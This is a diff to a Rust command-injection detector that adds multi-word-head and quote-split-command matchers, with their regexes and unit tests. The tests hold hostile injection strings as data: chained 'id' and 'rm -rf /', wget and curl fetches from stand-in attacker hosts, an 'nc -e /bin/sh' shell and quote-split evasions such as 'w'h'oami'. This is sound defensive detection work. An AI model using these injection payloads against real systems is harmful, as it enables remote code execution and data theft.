@@ -142,8 +142,47 @@ static RCE_DESCS: &[&str] = &[
 //       * (g) behind the value-like head of shape 4, a run holding any blank
 //         but a space, tab or line feed, then any separator, with blanks
 //         allowed after it (`127.0.0.1\u{a0}; id`, `127.0.0.1\u{a0}|id`).
+//         The run also takes an invisible non-blank, a control or a
+//         zero-width char (`x=1\u{200b}|id`, B57): the head stops at it, and
+//         a shell reads it as part of the word in front of the separator.
+//  8. **A command behind a head of any length** (B57). The one-token head of
+//     (1) is what an attacker controls, so a blank, an option or a quote put
+//     in front of the separator (`8.8.8.8 -c 1;id`, `a b&&id`) took a command
+//     out of branches (a)-(c). Here the head is free, and what follows the
+//     command decides instead, in three branches (see [`MultiTokenHead`]):
+//       * (h1) a `;`, `&` or backtick separator (one or two of them) or `||`,
+//         right behind a char that is neither blank nor a separator, then a
+//         command that ends the value (the end, or a `;`, `&`, backtick,
+//         quote, backslash, line break or `<` behind it and the spaces and
+//         tabs before it), or a command with a flag or path argument as in
+//         (d), or a word quoted whole as in shape 6. The `;` that closes a
+//         character reference (`&quot;`, `&#59;`) is no separator here.
+//         `rm is a Unix command; echo prints text`,
+//         `It is an example; id est, a case` and `The server is down; curl
+//         returns 503` stay clean: an ordinary word follows the command;
+//       * (h2) a lone `|` behind a head of two or more words that starts at
+//         the value (the start, or a `"`, `'` or `=`), with the same tails.
+//         A single word in front of the pipe stays shape 4's: `sort=name|id`
+//         and `{"shells":"sh|bash|zsh"}` are field lists;
+//       * (h3) a line break, with the blanks shape 5 allows around it, behind
+//         such a head, then a command that ends the value or a quoted word.
+//         Multi-line text stays clean because a line that starts after a
+//         line break is not at a value boundary.
+//     The space or tab in front of the separator stays refused in (h1) and
+//     (h2), as in (a)-(c): padded CSV and prose (`name    ;    id`, `cd /tmp
+//     && rm -rf build`) keep their verdicts.
+//  9. **A command word split by shell quoting right behind any separator**
+//     (B57): `;`, `&`, `|`, a backtick or a line break, the spaces and tabs
+//     after it, then a word that the quote removal below turns into a command
+//     name (`a b;n'c' evil 9001`, `x -c1;w'h'oami`). Splitting the command
+//     word is itself the evasion, so neither the head nor an argument is
+//     asked for, and the guard behind the name is looser than branch (a)'s:
+//     only a word char or a `.` (`w'h'oamix`, `w'h'oami.txt`) keeps it
+//     clean. A pipe, which (a) refuses for field lists (`|id|name|`), and an
+//     `=` or `-` (`;i'd'$1|x`, `;i'd'$1=`) do not: a field list holds no
+//     split command word.
 //
-// [`RceCheck::check`] also runs all five over a copy of each value with the
+// [`RceCheck::check`] also runs all of them over a copy of each value with the
 // shell's word-splitting quotes, empty expansions and line continuations
 // removed (see [`without_shell_quoting`]), so `w'h'oami`, `c"u"rl`,
 // `who$()ami` and `;$1 id` read as the commands a shell would run.
@@ -226,6 +265,330 @@ const RCE_001_PAD: &str = concat!(
     r"|cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64)",
     r"(?:$|[^\w=.|-])",
 );
+
+/// What RCE-001 shape 8's branches (h1) and (h2) ask of the text behind the
+/// separator and the spaces and tabs after it, anchored where that text
+/// starts (see [`MultiTokenHead`]):
+///
+/// * any command of branches (a) and (b) that ends the value: the end, or a
+///   `;`, `&`, backtick, quote, backslash (a JSON-escaped quote), line break
+///   or `<` (an XML end tag) behind it and the spaces and tabs before it. A
+///   `|` is not an end, so `|id|name|` stays a field list;
+/// * a destructive, exfiltration or unambiguous command with branch (d)'s
+///   flag or path argument;
+/// * `ls`, `dir`, `fish`, `exec`, `system`, `id` or `echo` with a flag or an
+///   absolute path as its first argument (`id -u`, `ls /`): a word that only
+///   holds a `/` somewhere (`and/or`) is not enough for these prose words;
+/// * shape 6's command word quoted whole.
+const RCE_001_HEAD_TAIL: &str = concat!(
+    r"\A(?:",
+    r"(?:whoami|uname|passthru|popen|mkfifo|chmod|nmap|ncat|wget|curl|bash|zsh",
+    r"|cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64)",
+    r#"[ \t]*(?:$|[;&`"'\\\r\n<])"#,
+    r"|",
+    r"(?:rm|chmod|chown|mkfifo|dd|shred|nc|ncat|netcat|wget|curl|base64|bash|sh|zsh|python[23]?|perl|ruby|php|cat",
+    r"|whoami|uname|passthru|popen|nmap)",
+    r"[ \t]+(?:[^\s;|&]{1,40}[ \t]+){0,1}(?:[-+]{1,2}[a-z0-9]|[^\s;|&]{0,40}/)",
+    r"|",
+    r"(?:ls|dir|fish|exec|system|id|echo)[ \t]+(?:[-+]{1,2}[a-z0-9]|/)",
+    r"|",
+    r#"(?:'(?:whoami|uname)'|\\?"(?:whoami|uname)\\?")[ \t]*(?:$|[;|&`\r\n"\\])"#,
+    r"|(?:'(?:whoami|uname|curl|wget|nc|ncat|netcat|nmap|bash|zsh|sh|python[23]?|perl|ruby|php|cat|rm|chmod|base64|mkfifo)'",
+    r#"|\\?"(?:whoami|uname|curl|wget|nc|ncat|netcat|nmap|bash|zsh|sh|python[23]?|perl|ruby|php|cat|rm|chmod|base64|mkfifo)\\?")"#,
+    r#"[ \t]+(?:[-+]{1,2}[a-z0-9]|[^\s;,'"|&]{0,40}[/.:0-9])"#,
+    r")",
+);
+
+/// What RCE-001 shape 8's branch (h3) asks of the text behind the line break
+/// and the line blanks after it, anchored where that text starts: a command of
+/// branches (a) and (b) that ends the value (only blanks and line breaks up to
+/// the end, or a `;`, `&`, backtick, quote, backslash or `<` behind it and the
+/// spaces and tabs before it), or shape 6's command word quoted whole. A
+/// command with an argument on a line of its own is shape 5's: behind a head
+/// of words it is a pasted transcript (`Steps: cd /srv/app\nls -la`).
+const RCE_001_HEAD_LINE_TAIL: &str = concat!(
+    r"\A(?:",
+    r"(?:whoami|uname|passthru|popen|mkfifo|chmod|nmap|ncat|wget|curl|bash|zsh",
+    r"|cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64)",
+    r#"(?:[ \t\r\n\x0b\x0c]*$|[ \t]*[;&`"'\\<])"#,
+    r"|",
+    r#"(?:'(?:whoami|uname)'|\\?"(?:whoami|uname)\\?")[ \t]*(?:$|[;|&`\r\n"\\])"#,
+    r"|(?:'(?:whoami|uname|curl|wget|nc|ncat|netcat|nmap|bash|zsh|sh|python[23]?|perl|ruby|php|cat|rm|chmod|base64|mkfifo)'",
+    r#"|\\?"(?:whoami|uname|curl|wget|nc|ncat|netcat|nmap|bash|zsh|sh|python[23]?|perl|ruby|php|cat|rm|chmod|base64|mkfifo)\\?")"#,
+    r#"[ \t]+(?:[-+]{1,2}[a-z0-9]|[^\s;,'"|&]{0,40}[/.:0-9])"#,
+    r")",
+);
+
+/// RCE-001 shape 9: a command name, then the end or any char but a word char
+/// or a `.`. Matched on the command word after its quote removal, followed by
+/// the char that followed the word in the value (see
+/// [`MultiTokenHead::split_matches`]).
+const RCE_001_SPLIT_WORD: &str = concat!(
+    r"\A(?:whoami|uname|passthru|popen|mkfifo|chmod|nmap|ncat|wget|curl|bash|zsh",
+    r"|cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64",
+    r"|chown|dd|shred|netcat)",
+    r"(?:$|[^\w.])",
+);
+
+/// RCE-001 shapes 8 and 9 (B57): a command behind a head of any length, and a
+/// command word split by shell quoting behind any separator. Matched from the
+/// separators, like [`SeparatorShape`]: each separator is found once, the head
+/// in front of it is read back to the nearest delimiter, and an anchored regex
+/// reads the text behind it. The regex the three branches of shape 8 replace
+/// is the oracle of the Lane 1 exactness test (`tests/lane1_exact_parity.rs`):
+///
+/// ```text
+/// (?:[^\s;&|`#A-Za-z0-9]|(?:^|[^&#A-Za-z0-9])[#A-Za-z0-9]+)(?:[;&`]{1,2}|\|\|)[ \t]*TAIL
+/// |&[#A-Za-z0-9]+(?:[&`][;&`]?|\|\|)[ \t]*TAIL
+/// |(?:^|["'=])HEAD\|[ \t]*TAIL
+/// |(?:^|["'=])HEAD[^\S\r\n]*[\r\n][\r\n \t\x0b\x0c]*LINE_TAIL
+/// ```
+///
+/// with `HEAD` = ``[^"'=;|&`\r\n]*[^\s"'=;|&`][^\S\r\n]+[^"'=;|&`\r\n]*[^\s"'=;|&`]``
+/// and `TAIL`, `LINE_TAIL` the bodies of [`RCE_001_HEAD_TAIL`] and
+/// [`RCE_001_HEAD_LINE_TAIL`].
+///
+/// **Linear time.** A head is read back from its separator over chars that
+/// are not delimiters (`"`, `'`, `=`, `;`, `|`, `&`, backtick, CR, LF), so no
+/// two heads overlap. The spaces and tabs behind a separator end at the next
+/// separator, and a command word holds no separator, so each is read for at
+/// most two separator lengths. The anchored regexes read a bounded number of
+/// chars past the command, apart from a run of blanks behind it, which ends at
+/// the next separator or the end.
+struct MultiTokenHead {
+    tail: Regex,
+    line_tail: Regex,
+    split: Regex,
+}
+
+impl MultiTokenHead {
+    fn build() -> Option<Self> {
+        Some(Self {
+            tail: RCE_001_HEAD_TAIL_REGEX.build()?,
+            line_tail: RCE_001_HEAD_LINE_TAIL_REGEX.build()?,
+            split: RCE_001_SPLIT_WORD_REGEX.build()?,
+        })
+    }
+
+    /// Shape 8 or shape 9 matches `value`.
+    fn matches(&self, value: &str) -> bool {
+        value.contains([';', '&', '|', '`', '\r', '\n'])
+            && (self.chain_matches(value)
+                || self.pipe_matches(value)
+                || self.line_matches(value)
+                || self.split_matches(value))
+    }
+
+    /// Branch (h1): a `;`, `&` or backtick separator (one or two) or `||` right
+    /// behind a char that is neither blank nor a separator, then the tail. The
+    /// first `&` of a padded ` && ` is not the char in front of the second,
+    /// and the `;` that closes a character reference (`&quot;`, `&#59;`) is no
+    /// separator: HTML-escaped text (`{&quot;id&quot;:5}`, `User&nbsp;id`)
+    /// stays clean, and an XML body's references are read through its members.
+    fn chain_matches(&self, value: &str) -> bool {
+        let bytes = value.as_bytes();
+        value.match_indices([';', '&', '`', '|']).any(|(at, _)| {
+            value
+                .get(..at)
+                .and_then(|front| front.chars().next_back())
+                .is_some_and(|c| !c.is_whitespace() && !matches!(c, ';' | '&' | '|' | '`'))
+                && !(bytes.get(at) == Some(&b';') && closes_a_reference(bytes, at))
+                && chain_lengths(bytes, at).any(|len| tail_matches(&self.tail, value, at + len))
+        })
+    }
+
+    /// Branch (h2): a lone `|` behind a head of two or more words that starts
+    /// at the value, then the tail. A `||` is (h1)'s: its first `|` has no
+    /// command behind it, and its second has a `|` in front.
+    fn pipe_matches(&self, value: &str) -> bool {
+        value
+            .match_indices('|')
+            .any(|(bar, _)| tail_matches(&self.tail, value, bar + 1) && words_from_value_start_end_at(value, bar))
+    }
+
+    /// Branch (h3): a line break behind a head of two or more words that starts
+    /// at the value, with blanks other than a line break between them and line
+    /// blanks after it, then the line tail. As in shape 5, the break the
+    /// pattern names is the first of the run of line blanks in front of the
+    /// command, and each such run is read once.
+    fn line_matches(&self, value: &str) -> bool {
+        let bytes = value.as_bytes();
+        let mut from = 0;
+        while let Some(found) = bytes
+            .get(from..)
+            .and_then(|rest| rest.iter().position(|&b| b == b'\r' || b == b'\n'))
+        {
+            let first_break = from + found;
+            let command = first_break
+                + 1
+                + bytes
+                    .get(first_break + 1..)
+                    .unwrap_or_default()
+                    .iter()
+                    .take_while(|&&b| matches!(b, b'\r' | b'\n' | b' ' | b'\t' | 0x0b | 0x0c))
+                    .count();
+            if value
+                .get(command..)
+                .is_some_and(|rest| starts_like_a_tail(rest) && self.line_tail.is_match(rest))
+                && value.get(..first_break).is_some_and(|front| {
+                    // The blanks in front of the break hold no line break; a
+                    // break in front of them ends the head empty.
+                    let head_end = front
+                        .char_indices()
+                        .rev()
+                        .find(|&(_, c)| !c.is_whitespace() || c == '\r' || c == '\n')
+                        .map_or(0, |(at, c)| at + c.len_utf8());
+                    words_from_value_start_end_at(value, head_end)
+                })
+            {
+                return true;
+            }
+            from = command;
+        }
+        false
+    }
+
+    /// Shape 9: a `;`, `&`, `|`, backtick or line break, the spaces and tabs
+    /// after it, then a word of `[A-Za-z0-9_'"\\^$@*!{}()]` that the shell's
+    /// quote removal ([`without_shell_quoting`]) changes into a command name,
+    /// and no word char or `.` behind the word.
+    ///
+    /// A word changes only when it holds a `$`, or a quoting byte that is
+    /// neither its first nor its last byte, so only such a word is copied.
+    fn split_matches(&self, value: &str) -> bool {
+        let bytes = value.as_bytes();
+        value.match_indices([';', '&', '|', '`', '\r', '\n']).any(|(at, _)| {
+            let start = at + 1 + blanks_after(bytes, at + 1);
+            let word_len = bytes
+                .get(start..)
+                .unwrap_or_default()
+                .iter()
+                .take_while(|&&b| is_command_word_byte(b))
+                .count();
+            let Some(word) = value.get(start..start + word_len) else {
+                return false;
+            };
+            if !may_change_under_quote_removal(word.as_bytes()) {
+                return false;
+            }
+            without_shell_quoting(word).is_some_and(|mut joined| {
+                if let Some(next) = value.get(start + word_len..).and_then(|rest| rest.chars().next()) {
+                    joined.push(next);
+                }
+                self.split.is_match(&joined)
+            })
+        })
+    }
+}
+
+/// `re` matches where the spaces and tabs behind `after` end.
+fn tail_matches(re: &Regex, value: &str, after: usize) -> bool {
+    let command = after + blanks_after(value.as_bytes(), after);
+    value
+        .get(command..)
+        .is_some_and(|rest| starts_like_a_tail(rest) && re.is_match(rest))
+}
+
+/// The lengths, 1 or 2, of shape 8 (h1)'s separators that start at `at`: one
+/// or two of `;`, `&` and a backtick, or `||`.
+fn chain_lengths(bytes: &[u8], at: usize) -> impl Iterator<Item = usize> {
+    let is_chain = |b: Option<&u8>| matches!(b, Some(b';' | b'&' | b'`'));
+    let (first, second) = (bytes.get(at), bytes.get(at + 1));
+    let one = is_chain(first);
+    let two = (is_chain(first) && is_chain(second)) || (first == Some(&b'|') && second == Some(&b'|'));
+    [(one, 1), (two, 2)]
+        .into_iter()
+        .filter_map(|(holds, len)| holds.then_some(len))
+}
+
+/// Whether the `;` at `at` closes a character reference: one or more ASCII
+/// letters, digits or `#` in front of it, and a `&` in front of those. Reads
+/// back over that run only, which ends at the char in front of it, so no two
+/// `;` read the same bytes.
+fn closes_a_reference(bytes: &[u8], at: usize) -> bool {
+    let front = bytes.get(..at).unwrap_or_default();
+    let name = front
+        .iter()
+        .rev()
+        .take_while(|&&b| b.is_ascii_alphanumeric() || b == b'#')
+        .count();
+    name > 0 && front.len().checked_sub(name + 1).and_then(|amp| front.get(amp)) == Some(&b'&')
+}
+
+/// The number of spaces and tabs that start `bytes[from..]`.
+fn blanks_after(bytes: &[u8], from: usize) -> usize {
+    bytes
+        .get(from..)
+        .unwrap_or_default()
+        .iter()
+        .take_while(|&&b| b == b' ' || b == b'\t')
+        .count()
+}
+
+/// Whether `rest` can start a tail of shape 8: a command (a lowercase letter)
+/// or shape 6's quoted word (a quote, or the backslash of a JSON-escaped one).
+/// Spares a regex call at most separators.
+fn starts_like_a_tail(rest: &str) -> bool {
+    rest.as_bytes()
+        .first()
+        .is_some_and(|b| b.is_ascii_lowercase() || matches!(b, b'\'' | b'"' | b'\\'))
+}
+
+/// A delimiter that ends shape 8's head, read backwards: a value opener
+/// (`"`, `'`, `=`), a separator (`;`, `|`, `&`, backtick) or a line break.
+const fn is_head_delimiter(c: char) -> bool {
+    matches!(c, '"' | '\'' | '=' | ';' | '|' | '&' | '`' | '\r' | '\n')
+}
+
+/// Whether shape 8's head of two or more words ends at `end`: the chars in
+/// front of `end` back to the nearest delimiter are not empty, the last is not
+/// blank, a blank follows a char that is not, and that delimiter is a value
+/// opener (`"`, `'`, `=`) or the start of the value. This is
+/// `(?:^|["'=])HEAD` ending at `end`: the anchor of a match is the nearest
+/// delimiter, since the head holds none.
+fn words_from_value_start_end_at(value: &str, end: usize) -> bool {
+    let Some(front) = value.get(..end) else {
+        return false;
+    };
+    let mut chars = front.chars().rev();
+    if !chars
+        .next()
+        .is_some_and(|c| !c.is_whitespace() && !is_head_delimiter(c))
+    {
+        return false;
+    }
+    // Read backwards: a blank seen, then a char that is not blank in front of
+    // it, makes two words.
+    let (mut blank_seen, mut two_words) = (false, false);
+    for c in chars {
+        if is_head_delimiter(c) {
+            return two_words && matches!(c, '"' | '\'' | '=');
+        }
+        if c.is_whitespace() {
+            blank_seen = true;
+        } else if blank_seen {
+            two_words = true;
+        }
+    }
+    two_words
+}
+
+/// A byte of shape 9's command word: a word byte, a quoting byte, or a byte of
+/// an empty expansion.
+const fn is_command_word_byte(b: u8) -> bool {
+    is_shell_word(b) || is_shell_quoting(b) || matches!(b, b'$' | b'@' | b'*' | b'!' | b'{' | b'}' | b'(' | b')')
+}
+
+/// Whether [`without_shell_quoting`] can change the command word `word`: it
+/// holds a `$` (an empty expansion), or a quoting byte inside it. A quote that
+/// is its first or last byte only wraps it, and a word made only of quotes is
+/// no command, so neither is looked at again.
+fn may_change_under_quote_removal(word: &[u8]) -> bool {
+    word.contains(&b'$')
+        || word
+            .get(1..word.len().saturating_sub(1))
+            .is_some_and(|inner| inner.iter().copied().any(is_shell_quoting))
+}
 
 /// Fail-closed compile result (Low-1): see the equivalent comment in
 /// `sql_injection.rs` for the full rationale. `None` means the pattern set
@@ -388,9 +751,10 @@ const RCE_020_REGEX: Lane1Regex = Lane1Regex {
 /// RCE-020's rule index.
 const RCE_020_RULE: usize = 19;
 
-/// RCE-001's five shapes as standalone matchers: the four scoped shapes for
-/// every value, and all five for the copy of a value with its word-splitting
-/// quotes, empty expansions and line continuations removed.
+/// RCE-001's shapes as standalone matchers: the scoped shapes (4 to 9) for
+/// every value, and all of them, the base pattern included, for the copy of a
+/// value with its word-splitting quotes, empty expansions and line
+/// continuations removed.
 struct Rce001 {
     base: Regex,
     /// Shapes 4 (pipe) and 5 (line break), and shape 7's branch (g).
@@ -398,11 +762,13 @@ struct Rce001 {
     quoted: Regex,
     /// Shape 7's branches (e) and (f).
     pad: Regex,
+    /// Shapes 8 and 9.
+    head: MultiTokenHead,
 }
 
 impl Rce001 {
-    /// Shapes 4, 5, 6 and 7, each only on a value that holds its separator
-    /// (and, for shape 6, a quote; for shape 7, the blank it needs).
+    /// Shapes 4 to 9, each only on a value that holds its separator (and, for
+    /// shape 6, a quote; for shape 7, the blank it needs).
     fn scoped_shapes_match(&self, value: &str) -> bool {
         self.separators.pipe_matches(value)
             || self.separators.line_matches(value)
@@ -411,14 +777,19 @@ impl Rce001 {
                 && self.quoted.is_match(value))
             || (Self::may_hold_a_padded_separator(value)
                 && (self.pad.is_match(value) || self.separators.padded_matches(value)))
+            || self.head.matches(value)
     }
 
     /// Whether `value` can match shape 7 at all: every branch needs a blank in
-    /// `[^\S \t\n]`, which is a CR, VT or FF or a character that starts with a
-    /// byte of at least 0x80, and one of the separators `;`, `&`, `|` and a
-    /// backtick.
+    /// `[^\S \t\n]` or, in (g), an invisible non-blank, which is a CR, VT or
+    /// FF, another ASCII control but a tab or line feed, or a character that
+    /// starts with a byte of at least 0x80, and one of the separators `;`,
+    /// `&`, `|` and a backtick.
     fn may_hold_a_padded_separator(value: &str) -> bool {
-        value.bytes().any(|b| matches!(b, b'\r' | 0x0b | 0x0c) || b >= 0x80) && value.contains([';', '&', '|', '`'])
+        value
+            .bytes()
+            .any(|b| matches!(b, 0x00..=0x08 | 0x0b..=0x1f | 0x7f) || b >= 0x80)
+            && value.contains([';', '&', '|', '`'])
     }
 
     /// Every RCE-001 shape.
@@ -435,6 +806,7 @@ static RCE_001_MATCHERS: LazyLock<Option<Rce001>> = LazyLock::new(|| {
         separators: SeparatorShape::build()?,
         quoted: RCE_001_QUOTED_REGEX.build()?,
         pad: RCE_001_PAD_REGEX.build()?,
+        head: MultiTokenHead::build()?,
     })
 });
 
@@ -456,6 +828,25 @@ const RCE_001_PAD_REGEX: Lane1Regex = Lane1Regex {
     name: "RCE-001 padded separator e/f",
     patterns: &[RCE_001_PAD],
     ..RCE_001_BASE_REGEX
+};
+/// The anchored regexes of shapes 8 and 9, each run only where a command may
+/// start, at the default lazy DFA cache capacity.
+const RCE_001_HEAD_TAIL_REGEX: Lane1Regex = Lane1Regex {
+    name: "RCE-001 multi-token head tail",
+    patterns: &[RCE_001_HEAD_TAIL],
+    set: false,
+    finds: false,
+    dfa_size_limit: DFA_2_MIB,
+};
+const RCE_001_HEAD_LINE_TAIL_REGEX: Lane1Regex = Lane1Regex {
+    name: "RCE-001 multi-token head line tail",
+    patterns: &[RCE_001_HEAD_LINE_TAIL],
+    ..RCE_001_HEAD_TAIL_REGEX
+};
+const RCE_001_SPLIT_WORD_REGEX: Lane1Regex = Lane1Regex {
+    name: "RCE-001 split command word",
+    patterns: &[RCE_001_SPLIT_WORD],
+    ..RCE_001_HEAD_TAIL_REGEX
 };
 
 /// `value` with the empty shell expansions, the line continuations and the
@@ -764,6 +1155,7 @@ impl RceCheck {
             || rce_001.quoted.is_match(value)
             || rce_001.pad.is_match(value)
             || rce_001.separators.padded_matches(value)
+            || rce_001.head.matches(value)
         {
             rules.push(RCE_001_RULE);
         }
@@ -781,6 +1173,9 @@ impl RceCheck {
             RCE_001_BASE_REGEX,
             RCE_001_QUOTED_REGEX,
             RCE_001_PAD_REGEX,
+            RCE_001_HEAD_TAIL_REGEX,
+            RCE_001_HEAD_LINE_TAIL_REGEX,
+            RCE_001_SPLIT_WORD_REGEX,
         ];
         regexes.extend(SeparatorShape::REGEXES);
         regexes
@@ -886,6 +1281,24 @@ mod tests {
             }),
             geo: None,
         }
+    }
+
+    /// Shapes 8 and 9 compile: a pattern that did not would fail the whole
+    /// detector closed (`RCE-000`).
+    #[test]
+    fn multi_token_head_regexes_compile() {
+        for regex in [
+            RCE_001_HEAD_TAIL_REGEX,
+            RCE_001_HEAD_LINE_TAIL_REGEX,
+            RCE_001_SPLIT_WORD_REGEX,
+        ] {
+            for pattern in regex.patterns {
+                if let Err(e) = Regex::new(pattern) {
+                    panic!("{} does not compile: {e}", regex.name);
+                }
+            }
+        }
+        assert!(RCE_001_MATCHERS.is_some());
     }
 
     #[test]
@@ -1633,17 +2046,29 @@ mod tests {
     }
 
     /// Shape 7's gate admits every value the pattern can match: each member of
-    /// `[^\S \t\n]` is a CR, VT or FF or a non-ASCII character.
+    /// `[^\S \t\n]`, and each invisible non-blank (g) takes, is a CR, VT or
+    /// FF, another ASCII control but a tab or line feed, or a non-ASCII
+    /// character.
     #[test]
     fn padded_separator_gate_admits_every_blank_of_shape_7() {
         let blank = Regex::new(r"\A[^\S \t\n]\z").unwrap();
         for b in 0..0x80_u8 {
             let c = char::from(b);
-            if blank.is_match(c.encode_utf8(&mut [0; 4])) {
-                assert!(matches!(b, b'\r' | 0x0b | 0x0c), "ASCII blank {b:#04x}");
+            let value = format!("=1{c}|id");
+            if blank.is_match(c.encode_utf8(&mut [0; 4])) || c.is_control() && !c.is_whitespace() {
+                assert!(Rce001::may_hold_a_padded_separator(&value), "ASCII blank {b:#04x}");
             }
         }
-        for value in ["1\r;id", "1\x0b;id", "1\x0c|id", "1\u{a0}&&id", "1\u{3000}`id`"] {
+        for value in [
+            "1\r;id",
+            "1\x0b;id",
+            "1\x0c|id",
+            "1\u{a0}&&id",
+            "1\u{3000}`id`",
+            "1\u{1}|id",
+            "1\u{7f}|id",
+            "1\u{200b}|id",
+        ] {
             assert!(Rce001::may_hold_a_padded_separator(value), "{value:?}");
         }
         // No separator, or no such blank.
@@ -1793,6 +2218,261 @@ mod tests {
         assert_eq!(check.matched_rules("x=$(cat /etc/passwd)"), [1, 3]);
     }
 
+    /// The shape 8 and 9 matcher, built once.
+    fn head() -> &'static MultiTokenHead {
+        &RCE_001_MATCHERS.as_ref().unwrap().head
+    }
+
+    /// Shape 8 (h1): a glued `;`, `&`, `&&`, `||` or backtick behind any head,
+    /// then a command that ends the value or carries a flag or path, or a
+    /// whole quoted word.
+    #[test]
+    fn command_behind_a_glued_separator_and_any_head_is_detected() {
+        for value in [
+            "a b;id",
+            "8.8.8.8 -c 1;id",
+            "ping -c 1 example.com;id",
+            "a b&&id",
+            "a b||id",
+            "a b&id",
+            "a b`id`",
+            "a b; id",
+            "a b;\tid   ",
+            "a b;id;",
+            "a b;id&x=1",
+            "{\"host\":\"a b;id\"}",
+            "<h>a b;id</h>",
+            "a b;id\nmore",
+            "a b;uname -a",
+            "a b;ls -la",
+            "a b;id -u",
+            "a b;echo -n x",
+            "a b;ls /",
+            "a b;rm -rf /",
+            "a b;wget http://evil.example/x",
+            "a b;curl evil.example/s",
+            "a b;nc -e /bin/sh x",
+            "a b;'whoami'",
+            "a b;'curl' http://evil.tld/x",
+            "\"quoted head\";id",
+            "x&y&&id",
+        ] {
+            assert!(head().chain_matches(value), "shape 8 (h1) must match {value:?}");
+            assert!(head().matches(value), "shape 8 must match {value:?}");
+        }
+    }
+
+    /// Shape 8 (h1) keeps RCE-001's limits: an ordinary word after the
+    /// command, a padded separator, a separator glued to another, a `|`
+    /// after the command, and the `;` of a character reference.
+    #[test]
+    fn prose_and_padded_separators_stay_clean_in_the_chain_branch() {
+        for value in [
+            "rm is a Unix command; echo prints text",
+            "It is a classic example; id est, a model case",
+            "The server is down; curl returns 503",
+            "I have a dog; cat and dog are friends",
+            "Total: 5 items; ls output below",
+            "Please restart the service; then check the logs",
+            "a b ;id",
+            "name    ;    id",
+            "cd /tmp && rm -rf build",
+            "x=1\r\n&& echo\r\n",
+            "cost=$1;id=7",
+            "sid=abc123; id=42; path=/",
+            "a b;id|name",
+            "a b;ids",
+            "a b;id.txt",
+            "{&quot;id&quot;:5}",
+            "<td>User&nbsp;id&nbsp;</td>",
+            "Tom&nbsp;cat",
+            "a b;\"tool\";\"curl\"",
+            "x;'whoami' is a command",
+            "a b;\nid",
+            "rock & roll",
+            "5 && 6",
+            "R&D",
+        ] {
+            assert!(!head().chain_matches(value), "shape 8 (h1) must not match {value:?}");
+        }
+    }
+
+    /// Shape 8 (h2) and (h3): a lone pipe or a line break behind two or more
+    /// words that start at the value.
+    #[test]
+    fn pipe_and_line_break_behind_two_words_are_detected() {
+        for value in [
+            "a b|id",
+            "a b|whoami",
+            "host=a b|id",
+            "{\"host\":\"a b|id\"}",
+            "8.8.8.8 -c 1|id",
+            "a b|cat /etc/hosts",
+            "a b|base64 -d",
+            "a b|'cat' /etc/hosts",
+            " a b|id",
+        ] {
+            assert!(head().pipe_matches(value), "shape 8 (h2) must match {value:?}");
+        }
+        for value in [
+            "a b\nid",
+            "a b\r\nid",
+            "a b \nid",
+            "a b\n\n  id\n",
+            "host=a b\nid&x=1",
+            "{\"host\":\"a b\nid\"}",
+            "a b\nwhoami",
+            "a b\n'uname' -a",
+        ] {
+            assert!(head().line_matches(value), "shape 8 (h3) must match {value:?}");
+        }
+    }
+
+    /// A single word in front of the pipe or the break, a head that does not
+    /// start at the value, or a command that does not end it stays clean.
+    #[test]
+    fn field_lists_and_multi_line_text_stay_clean_in_the_pipe_and_line_branches() {
+        for value in [
+            "sort=name|id",
+            "x|id",
+            "{\"shells\":\"sh|bash|zsh\"}",
+            "{\"filter\":\"user type|id|name\"}",
+            "name | id | email",
+            "a b |id",
+            "Home|About us|id",
+            "Status: done|id 42 closed",
+            "a b||id",
+        ] {
+            assert!(!head().pipe_matches(value), "shape 8 (h2) must not match {value:?}");
+        }
+        for value in [
+            "x\nid",
+            "Skills:\npython\nruby\nperl",
+            "Fields:\nfirst name\nid\nemail",
+            "Hello there\ncat food is on sale",
+            "Steps: cd /srv/app\nls -la\nthen open the page",
+            "a b\n\u{a0}\nid",
+            "line one\na b\nid",
+            "a b;\nid",
+        ] {
+            assert!(!head().line_matches(value), "shape 8 (h3) must not match {value:?}");
+        }
+    }
+
+    /// Shape 9: a command word split by shell quoting behind any separator,
+    /// with no head and no argument asked for.
+    #[test]
+    fn split_command_word_behind_any_separator_is_detected() {
+        for value in [
+            "a b;n'c' evil 9001",
+            "a b;w'h'oami",
+            "a b|w'h'oami",
+            "x -c1&&w\"h\"oami",
+            "a b ;e'c'ho pwned",
+            "a b\n  c'a't x",
+            "a b;who$()ami",
+            "a b;\"$1\"id",
+            "a b;i''d",
+            "{\"cmd\":\"a;wh\\\"o\\\"ami x\"}",
+            "a b;p'y'thon3 x",
+            // B55b review P3-1: the char behind the joined name may be a pipe,
+            // an `=` or a `-`.
+            "192.0.2.1;i'd'$1|x",
+            "192.0.2.1;w'h'oami$1|x",
+            "192.0.2.1\u{a0};i'd'$1|x",
+            "192.0.2.1;i'd'$1=",
+            "192.0.2.1;i'd'$1-x",
+            "x;i'd'|x",
+        ] {
+            assert!(head().split_matches(value), "shape 9 must match {value:?}");
+        }
+        for value in [
+            "ok; i'd say yes",
+            "a b;'whoami' is a command",
+            "\"name\";\"id\"",
+            "a b;w'h'oami'",
+            "a b;w'h'oami.txt",
+            "a b;w'h'oamix",
+            "It's O'Brien's turn; echo the results",
+            "a b;$1 id",
+            "x;rock'n'roll",
+            "x;i'd'_x",
+            "x;w'h'oami.sh",
+            "val=$!;id=9",
+            "sed -e \"s/a/$1/\" ; id=3",
+            "x;id|y",
+        ] {
+            assert!(!head().split_matches(value), "shape 9 must not match {value:?}");
+        }
+    }
+
+    #[test]
+    fn the_multi_token_head_starts_at_a_value_boundary() {
+        let ends = |value: &str| words_from_value_start_end_at(value, value.len());
+        assert!(ends("a b"));
+        assert!(ends("x=a b"));
+        assert!(ends("{\"q\":\"a  b"));
+        assert!(ends("it's a b"));
+        assert!(!ends("ab"));
+        assert!(!ends("a b "));
+        assert!(!ends(" ab"));
+        assert!(!ends("x;a b"));
+        assert!(!ends("x\na b"));
+        assert!(!ends("x=a b="));
+        assert!(!ends(""));
+    }
+
+    #[test]
+    fn a_semicolon_closes_a_reference_only_behind_an_ampersand_and_a_name() {
+        let closes = |value: &str| closes_a_reference(value.as_bytes(), value.len() - 1);
+        assert!(closes("&quot;"));
+        assert!(closes("x&#59;"));
+        assert!(closes("&#x3b;"));
+        assert!(!closes("&;"));
